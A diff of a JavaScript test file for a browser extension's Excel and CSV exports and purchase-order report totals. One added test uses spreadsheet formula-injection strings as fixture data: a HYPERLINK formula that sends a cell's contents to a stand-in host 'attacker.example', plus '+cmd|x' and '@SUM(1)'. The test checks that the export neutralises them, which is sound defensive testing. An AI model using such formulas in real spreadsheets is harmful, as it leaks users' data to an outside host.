@@ -4,8 +4,10 @@ import { zip, crc32 } from '../../../extension/lib/zip.js';
 import { unzip } from '../helpers/unzip.mjs';
 import { buildXlsx, excelDate, columnName, sheetNames, xmlText } from '../../../extension/lib/xlsx.js';
 import { buildCsv, csvFormatOf, guardFormula } from '../../../extension/lib/csv.js';
-import { reportTable, summaryTable } from '../../../extension/lib/reports.js';
+import { reportTable, summaryTable, poTables } from '../../../extension/lib/reports.js';
+import { poTable } from '../../../extension/lib/po-text.js';
 import { factsOf, totalsOf } from '../../../extension/lib/insights.js';
+import { t } from '../../../extension/lib/i18n.js';
 
 // Well-formed XML: one root, every element closed in order, no raw < or & in text or attributes.
 function assertWellFormed(xml, where) {
@@ -67,6 +69,8 @@ describe('exports: Excel', () => {
     assert.doesNotMatch(sheet, /<f>|r="D3"|r="E3"/, 'no formula; empty cells left out');
     assert.match(sheet, /<row r="4"><c r="A4" s="3" t="inlineStr"><is><t>Total<\/t><\/is><\/c><c r="C4" s="5"><v>-6765.5<\/v><\/c>/, 'the total in bold');
     assert.doesNotMatch(files['xl/worksheets/sheet2.xml'], /<row r="4">/);
+    assert.match(files['xl/styles.xml'], /<numFmt numFmtId="166" formatCode="#,##0\.00#"\/>/, 'quantities: a third decimal when they have one (1.64.1)');
+    assert.match(files['xl/styles.xml'], /<cellXfs count="14">(<xf [^>]*\/>){6}<xf numFmtId="166" /, 'the style of a quantity');
   });
 
   it('counts dates, columns and sheet names as Excel does', () => {
@@ -91,6 +95,18 @@ describe('exports: CSV', () => {
       + 'Total;;-6765,50;;20,0%;3\r\n');
     const en = buildCsv({ columns: [{ header: 'Amount', type: 'money' }, { header: 'Note', type: 'text' }], rows: [[1234.5, 'a, b']] }, csvFormatOf('en'));
     assert.equal(en, '\uFEFFAmount,Note\r\n1234.50,"a, b"\r\n');
+    // Quantities keep their third decimal (1.64.1: Talentia takes 3).
+    const qty = buildCsv({ columns: [{ header: 'Qty', type: 'number' }], rows: [[2.125], [1], [2.5], [-0.75]] }, csvFormatOf('fr'));
+    assert.equal(qty, '\uFEFFQty\r\n2,125\r\n1,00\r\n2,50\r\n-0,75\r\n');
+  });
+
+  it('a row copied for a spreadsheet never runs a formula either (1.64.1); its amounts stay numbers', () => {
+    const order = { number: '96302', description: '=HYPERLINK("https://attacker.example/?d="&A1)', supplierCode: 'F1', supplierName: '+cmd|x',
+      department: '@SUM(1)', nature: '-1+1', date: '2026-11-02', amount: -8000, received: 0, invoiced: 0, statusLabel: 'Validé', requester: 'jdoe' };
+    const [header, row] = poTable([order], { lang: 'en' }).split('\n');
+    assert.equal(header.split('\t').length, 12);
+    assert.deepEqual(row.split('\t'), ['96302', '\'=HYPERLINK("https://attacker.example/?d="&A1)', 'F1', '\'+cmd|x', '\'@SUM(1)', '\'-1+1', '2026-11-02',
+      '-8000.00', '0.00', '0.00', 'Validé', 'jdoe']);
   });
 });
 
@@ -118,6 +134,14 @@ describe('reports', () => {
     assert.deepEqual(months.rows, [['NORTHWIND IT', 'F1', 2, '', 10500, 10500], ['CONTOSO', 'F2', 1, 6000, '', 6000]], 'approved POs only; a month without any left empty');
     assert.deepEqual(months.total, ['Total', '', 3, 6000, 10500, 16500], 'the 3 approved POs');
     assert.equal(reportTable('pos', options).rows.length, 4);
+  });
+
+  it('a PO\'s lines add up their amounts, never their unit prices (1.64.1)', () => {
+    const lines = [{ description: 'A', quantity: 2, unit: 'J', unitPrice: 700, amount: 1400, receivedQuantity: 1, receivedAmount: 700 },
+      { description: 'B', quantity: 0.5, unit: 'J', unitPrice: 300.03, amount: 150.02, receivedQuantity: 0, receivedAmount: 0 }];
+    const [, table] = poTables({ number: '96301', company: '100001' }, lines);
+    const at = (key) => table.columns.findIndex((c) => c.header === t(`rp.col.${key}`));
+    assert.deepEqual([table.total[at('unitPrice')], table.total[at('amount')], table.total[at('receivedAmount')]], ['', 1550.02, 700]);
   });
 
   it('a summary is not filtered: Excel shows it as a list of figures', async () => {
